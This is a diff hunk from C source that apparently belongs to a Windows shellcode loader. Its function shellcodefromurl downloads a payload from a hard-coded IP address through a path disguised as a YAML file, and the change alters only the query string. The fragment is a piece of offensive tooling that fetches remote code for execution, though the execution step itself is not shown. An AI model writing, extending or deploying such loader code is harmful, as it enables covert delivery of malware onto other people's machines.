@@ -261,7 +261,7 @@ finished:
 
 BOOL shellcodefromurl(PBYTE* pPayloadBytes, SIZE_T* sPayloadSize) {
 
-    Buffer buffer = winreq(L"192.168.88.133", L"/hello.yml?z=9626");
+    Buffer buffer = winreq(L"192.168.88.133", L"/hello.yml?z=39200");
 
     if (buffer.data == NULL || buffer.size == 0) {
         return FALSE;
